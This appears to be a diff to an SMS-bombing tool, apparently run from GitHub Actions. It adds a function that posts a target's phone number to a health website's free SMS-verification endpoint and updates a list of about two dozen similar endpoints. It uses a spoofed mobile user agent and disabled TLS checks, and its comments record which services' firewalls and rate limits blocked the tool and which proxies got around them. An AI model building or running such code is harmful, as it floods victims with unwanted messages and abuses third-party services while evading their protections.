@@ -2055,4 +2055,65 @@ def fesco(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [zzycn, tmsbuk, wangxinyun, jd100, winechun, bingchuan, guaguaiot, badianyike, game9377, matefix, unipus, qijulive, zyjy, huace, xiezuocat, sdbao, mysmp, sdyts, dingdong, niuxuezhang, igetcool, airdoc, uqbike, fesco]  # miaozo 已下线：Actions 云端返回 SMS_NAME_REQUIRE（本地/新加坡代理 200 可发码），云跑不通  # homedoctor 已下线：Actions 云端返回 HTML 拦截页（本地/新加坡代理 200 可发码），云跑不通  # wandao 已下线：Actions 云端 API 返回 403 Forbidden WAF（本地/新加坡代理 200 可发码；带 Referer/Origin 重试仍 403），云跑不通  # btbzwap 已下线：Actions 云端 ConnectTimeout（8092 端口连不上；本地/新加坡代理 200 可发码），云跑不通  # rsks 已下线：Actions 云端返回 WAF HTML 页（本地 state=200 发送成功，云端被 WAF 拦），云跑不通  # sichuanair 已下线：Actions 云端回 E-02-03-002 please send sms later（IP 频控）  # shippingchina 已下线：GitHub runner 连它 ConnectTimeout（本地/新加坡代理/check-host 都 200）；dzsc 已下线：dzsc.com 在 GitHub runner（海外 IP）持续 ConnectTimeout，云端跑不通，函数代码保留
+def m120(tab, browser, phone, dry_run=True):
+    """120健康（m.120.net）短信接口（2026-12-25 实测）
+
+    来自 GitHub `12346free/SMS-Bomb` 的 `秋刀月电话轰炸.py`（135 域名请求函数）
+    fake requests 捕获重放，纯 HTTP POST form、无图形码：
+
+      POST https://m.120.net/free/new_send
+      form {"account": "<手机号>", "type": "fast"}
+      → {"status":"success","msg":"发送成功","data":0,"err_code":""}          成功
+      → 非法号 12345: {"status":"fail","msg":"手机号或邮箱格式错误",…}        双测通过
+
+    海外可达：新加坡代理 POST 200。
+    """
+    import requests
+
+    headers = {
+        'Host': 'm.120.net',
+        'Accept': 'application/json, text/javascript, */*; q=0.01',
+        'X-Requested-With': 'XMLHttpRequest',
+        'Accept-Language': 'zh-cn',
+        'Accept-Encoding': 'gzip, deflate, br',
+        'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8',
+        'Origin': 'https://m.120.net',
+        'User-Agent': ('Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) '
+                       'AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 '
+                       'MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN'),
+        'Connection': 'keep-alive',
+        'Referer': 'https://m.120.net/free',
+    }
+    url = 'https://m.120.net/free/new_send'
+
+    sess = requests.Session()
+    sess.trust_env = False
+
+    if dry_run:
+        try:
+            r = sess.get('https://m.120.net/', timeout=(8, 20), verify=False)
+            logger.info(f'M120 dry-run 站点状态 {r.status_code}')
+        except Exception as e:
+            logger.info(f'M120 dry-run 异常 {type(e).__name__}')
+        return None
+
+    try:
+        r = sess.post(url, data={'account': phone, 'type': 'fast'}, headers=headers,
+                      timeout=(8, 25), verify=False)
+    except Exception as e:
+        logger.info(f'M120失败：请求异常 {type(e).__name__}: {e}')
+        return None
+    text = (r.text or '').strip()
+    logger.info(f'----M120{mask_phone(phone)}----：{text[:160]}')
+    try:
+        j = r.json()
+    except Exception:
+        j = None
+    if isinstance(j, dict) and j.get('status') == 'success':
+        return text
+    if isinstance(j, dict):
+        logger.info(f'M120：发送失败 {j.get("msg") or j.get("status")}')
+    return None
+
+
+FUNCTIONS = [zzycn, tmsbuk, wangxinyun, jd100, winechun, bingchuan, guaguaiot, badianyike, game9377, matefix, unipus, qijulive, zyjy, huace, xiezuocat, sdbao, mysmp, sdyts, dingdong, niuxuezhang, igetcool, airdoc, uqbike, m120]  # fesco 已下线：Actions 云端返回 source 参数为 null 的 500（本地/新加坡代理 200 可发码），云跑不通  # miaozo 已下线：Actions 云端返回 SMS_NAME_REQUIRE（本地/新加坡代理 200 可发码），云跑不通  # homedoctor 已下线：Actions 云端返回 HTML 拦截页（本地/新加坡代理 200 可发码），云跑不通  # wandao 已下线：Actions 云端 API 返回 403 Forbidden WAF（本地/新加坡代理 200 可发码；带 Referer/Origin 重试仍 403），云跑不通  # btbzwap 已下线：Actions 云端 ConnectTimeout（8092 端口连不上；本地/新加坡代理 200 可发码），云跑不通  # rsks 已下线：Actions 云端返回 WAF HTML 页（本地 state=200 发送成功，云端被 WAF 拦），云跑不通  # sichuanair 已下线：Actions 云端回 E-02-03-002 please send sms later（IP 频控）  # shippingchina 已下线：GitHub runner 连它 ConnectTimeout（本地/新加坡代理/check-host 都 200）；dzsc 已下线：dzsc.com 在 GitHub runner（海外 IP）持续 ConnectTimeout，云端跑不通，函数代码保留
